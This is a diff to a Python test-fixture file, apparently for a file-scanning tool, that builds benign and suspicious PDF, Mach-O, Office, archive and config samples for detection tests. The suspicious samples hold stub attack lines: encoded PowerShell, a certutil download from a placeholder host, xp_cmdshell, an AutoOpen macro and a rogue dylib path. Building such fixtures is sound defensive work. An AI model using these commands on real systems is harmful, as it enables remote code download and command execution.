@@ -129,7 +129,7 @@ SUSPICIOUS_HTML = """<!doctype html>
 """
 
 BENIGN_JSON = '{"name": "calculator", "version": 1, "enabled": true}\n'
-SUSPICIOUS_JSON = '{"endpoint": "https://json.example.net/x", "callback": "203.0.113.44"}\n'
+SUSPICIOUS_JSON = '{"endpoint": "https://json.example.net/x", "callback": "203.0.113.44", "command": "powershell -enc SQBFAFgA"}\n'
 
 
 def _zip_bytes(
@@ -532,23 +532,119 @@ def malformed_elf() -> bytes:
     return b"\x7fELF" + b"\x00" * 12
 
 
-def suspicious_pdf() -> bytes:
-    return (
-        b"%PDF-1.7\n1 0 obj\n<< /Type /Catalog /OpenAction << /S /JavaScript "
-        b"/JS (app.alert('x')) >> >>\nendobj\n%%EOF\n"
-    )
+def _pdf_bytes(objects: dict[int, bytes]) -> bytes:
+    out = bytearray(b"%PDF-1.4\n%\xe2\xe3\xcf\xd3\n")
+    offsets: dict[int, int] = {}
+    for number in sorted(objects):
+        offsets[number] = len(out)
+        out += f"{number} 0 obj\n".encode("ascii")
+        out += objects[number] + b"\nendobj\n"
+    xref_pos = len(out)
+    max_number = max(objects)
+    out += f"xref\n0 {max_number + 1}\n".encode("ascii")
+    out += b"0000000000 65535 f \n"
+    for number in range(1, max_number + 1):
+        if number in offsets:
+            out += f"{offsets[number]:010d} 00000 n \n".encode("ascii")
+        else:
+            out += b"0000000000 65535 f \n"
+    out += f"trailer\n<< /Size {max_number + 1} /Root 1 0 R >>\nstartxref\n{xref_pos}\n%%EOF\n".encode("ascii")
+    return bytes(out)
 
 
 def benign_pdf() -> bytes:
-    return b"%PDF-1.4\n1 0 obj\n<< /Type /Catalog >>\nendobj\n%%EOF\n"
+    return _pdf_bytes({
+        1: b"<< /Type /Catalog /Pages 2 0 R >>",
+        2: b"<< /Type /Pages /Kids [3 0 R] /Count 1 >>",
+        3: b"<< /Type /Page /Parent 2 0 R /MediaBox [0 0 200 200] >>",
+    })
+
+
+def suspicious_pdf() -> bytes:
+    return _pdf_bytes({
+        1: b"<< /Type /Catalog /Pages 2 0 R /OpenAction << /S /JavaScript /JS (app.alert('x')) >> >>",
+        2: b"<< /Type /Pages /Kids [3 0 R] /Count 1 >>",
+        3: b"<< /Type /Page /Parent 2 0 R /MediaBox [0 0 200 200] >>",
+    })
 
 
 def seven_zip_magic() -> bytes:
     return b"7z\xbc\xaf'\x1c" + b"\x00" * 32
 
 
+def seven_zip_header_valid() -> bytes:
+    tail = struct.pack("<QQI", 0, 0, 0)
+    start_crc = zlib.crc32(tail) & 0xFFFFFFFF
+    return b"7z\xbc\xaf'\x1c" + bytes([0, 4]) + struct.pack("<I", start_crc) + tail
+
+
 def rar_magic() -> bytes:
     return b"Rar!\x1a\x07\x00" + b"\x00" * 32
+
+
+def ooxml_macro_docm() -> bytes:
+    return _zip_bytes([
+        ("[Content_Types].xml", b'<?xml version="1.0"?><Types xmlns="http://schemas.openxmlformats.org/package/2006/content-types"></Types>'),
+        ("_rels/.rels", b'<?xml version="1.0"?><Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships"></Relationships>'),
+        ("word/document.xml", b'<w:document xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main"><w:body/></w:document>'),
+        ("word/vbaProject.bin", b'Attribute VB_Name = "Module1"\nSub AutoOpen()\nShell "cmd.exe"\nEnd Sub\n'),
+    ])
+
+
+def _macho64(
+    *,
+    segments: list[tuple[str, int]] | None = None,
+    libraries: list[str] | None = None,
+    interpreter: str = "/usr/lib/dyld",
+    rpath: str = "",
+    strings: bytes = b"hello\x00",
+    code_signature: bool = False,
+) -> bytes:
+    commands = bytearray()
+    segment_specs = segments or [("__TEXT", 5)]
+    for name, initprot in segment_specs:
+        raw_name = name.encode("ascii")[:16].ljust(16, b"\x00")
+        commands += struct.pack(
+            "<II16sQQQQIIII", 0x19, 72, raw_name, 0, 0, 0, 0, 7, initprot, 0, 0
+        )
+    for library in libraries or []:
+        encoded = library.encode("utf-8") + b"\x00"
+        size = (24 + len(encoded) + 7) & ~7
+        padded = encoded.ljust(size - 24, b"\x00")
+        commands += struct.pack("<IIIIII", 0xC, size, 24, 2, 0x10000, 0x10000) + padded
+    for cmd_id, value in ((0xE, interpreter), (0x8000001C, rpath)):
+        if not value:
+            continue
+        encoded = value.encode("utf-8") + b"\x00"
+        size = (12 + len(encoded) + 7) & ~7
+        padded = encoded.ljust(size - 12, b"\x00")
+        commands += struct.pack("<III", cmd_id, size, 12) + padded
+    commands += struct.pack("<IIQQ", 0x80000028, 24, 0x1000, 0)
+    if code_signature:
+        commands += struct.pack("<IIII", 0x1D, 16, 0, 0)
+    ncmds = 0
+    cursor = 0
+    payload = bytearray(commands)
+    while cursor < len(payload):
+        _, cmd_size = struct.unpack_from("<II", payload, cursor)
+        ncmds += 1
+        cursor += cmd_size
+    header = struct.pack("<IiiIIIII", 0xFEEDFACF, 0x01000007, 3, 2, ncmds, len(commands), 0, 0)
+    return header + bytes(commands) + strings
+
+
+def benign_macho() -> bytes:
+    return _macho64(libraries=["/usr/lib/libSystem.B.dylib"])
+
+
+def suspicious_macho() -> bytes:
+    return _macho64(
+        segments=[("__TEXT", 7)],
+        libraries=["/tmp/evil.dylib"],
+        rpath="@executable_path/../lib",
+        strings=b"http://macho.example.net/payload\x00",
+        code_signature=True,
+    )
 
 
 def ole_magic() -> bytes:
@@ -581,13 +677,17 @@ FIXTURES: dict[str, dict[str, object]] = {
     "benign_json": {"category": "source_generic_benign", "builder": lambda: BENIGN_JSON.encode("utf-8"), "extension": "json"},
     "suspicious_json": {"category": "source_generic_positive", "builder": lambda: SUSPICIOUS_JSON.encode("utf-8"), "extension": "json"},
     "benign_yaml": {"category": "source_generic_benign", "builder": lambda: b"name: calculator\nitems:\n  - add\n  - mul\n", "extension": "yaml"},
-    "suspicious_yaml": {"category": "source_generic_positive", "builder": lambda: b"endpoint: https://yaml.example.net/x\naddress: 203.0.113.71\n", "extension": "yaml"},
+    "suspicious_yaml": {"category": "source_generic_positive", "builder": lambda: b"endpoint: https://yaml.example.net/x\naddress: 203.0.113.71\ncommand: powershell -enc SQBFAFgA\n", "extension": "yaml"},
     "benign_xml": {"category": "source_generic_benign", "builder": lambda: b"<root><item>calculator</item></root>\n", "extension": "xml"},
-    "suspicious_xml": {"category": "source_generic_positive", "builder": lambda: b"<root><url>http://xml.example.net/x</url><ip>203.0.113.72</ip></root>\n", "extension": "xml"},
+    "suspicious_xml": {"category": "source_generic_positive", "builder": lambda: b"<root><url>http://xml.example.net/x</url><ip>203.0.113.72</ip><command>powershell -enc SQBFAFgA</command></root>\n", "extension": "xml"},
     "benign_css": {"category": "source_generic_benign", "builder": lambda: b"body { color: red; margin: 0; }\n", "extension": "css"},
+    "suspicious_css": {"category": "source_positive", "builder": lambda: b"body { background: url(javascript:alert(1)); behavior: url(x.htc); }\n", "extension": "css"},
     "benign_sql": {"category": "source_generic_benign", "builder": lambda: b"SELECT id FROM users WHERE active = 1;\n", "extension": "sql"},
+    "suspicious_sql": {"category": "source_positive", "builder": lambda: b"SELECT id FROM users; EXEC xp_cmdshell 'whoami';\n", "extension": "sql"},
     "benign_batch": {"category": "source_generic_benign", "builder": lambda: b"@echo off\necho hello\n", "extension": "bat"},
+    "suspicious_batch": {"category": "source_positive", "builder": lambda: b"@echo off\npowershell -enc SQBFAFgA\ncertutil -urlcache -f http://x.example.net/y.exe y.exe\n", "extension": "bat"},
     "benign_config": {"category": "source_generic_benign", "builder": lambda: b"[main]\nname=calculator\n", "extension": "ini"},
+    "suspicious_config": {"category": "source_positive", "builder": lambda: b"[main]\ncommand=powershell -enc SQBFAFgA\nautorun=1\n", "extension": "ini"},
     "benign_pe": {"category": "binary_benign", "builder": benign_pe, "extension": "exe"},
     "suspicious_pe": {"category": "binary_positive", "builder": suspicious_pe, "extension": "exe"},
     "high_entropy_pe": {"category": "binary_borderline", "builder": high_entropy_pe, "extension": "exe"},
@@ -595,6 +695,8 @@ FIXTURES: dict[str, dict[str, object]] = {
     "benign_elf": {"category": "binary_benign", "builder": benign_elf, "extension": "elf"},
     "suspicious_elf": {"category": "binary_positive", "builder": suspicious_elf, "extension": "elf"},
     "malformed_elf": {"category": "binary_malformed", "builder": malformed_elf, "extension": "elf"},
+    "benign_macho": {"category": "binary_benign", "builder": benign_macho, "extension": "macho"},
+    "suspicious_macho": {"category": "binary_positive", "builder": suspicious_macho, "extension": "macho"},
     "benign_zip": {"category": "archive_benign", "builder": benign_zip, "extension": "zip"},
     "malicious_zip_traversal_symlink": {"category": "archive_positive", "builder": malicious_zip_traversal_symlink, "extension": "zip"},
     "zip_bomb_ratio": {"category": "archive_bomb", "builder": zip_bomb_ratio, "extension": "zip"},
@@ -615,7 +717,9 @@ FIXTURES: dict[str, dict[str, object]] = {
     "xz_single_stream": {"category": "archive_borderline", "builder": xz_single_stream, "extension": "xz"},
     "benign_pdf": {"category": "document_benign", "builder": benign_pdf, "extension": "pdf"},
     "suspicious_pdf": {"category": "document_positive", "builder": suspicious_pdf, "extension": "pdf"},
+    "ooxml_macro_docm": {"category": "archive_positive", "builder": ooxml_macro_docm, "extension": "docm"},
     "seven_zip_magic": {"category": "archive_unsupported_parser", "builder": seven_zip_magic, "extension": "7z"},
+    "seven_zip_header_valid": {"category": "archive_borderline", "builder": seven_zip_header_valid, "extension": "7z"},
     "rar_magic": {"category": "archive_unsupported_parser", "builder": rar_magic, "extension": "rar"},
     "ole_magic": {"category": "document_unsupported_parser", "builder": ole_magic, "extension": "doc"},
     "binary_blob": {"category": "binary_unknown", "builder": binary_blob, "extension": "bin"},
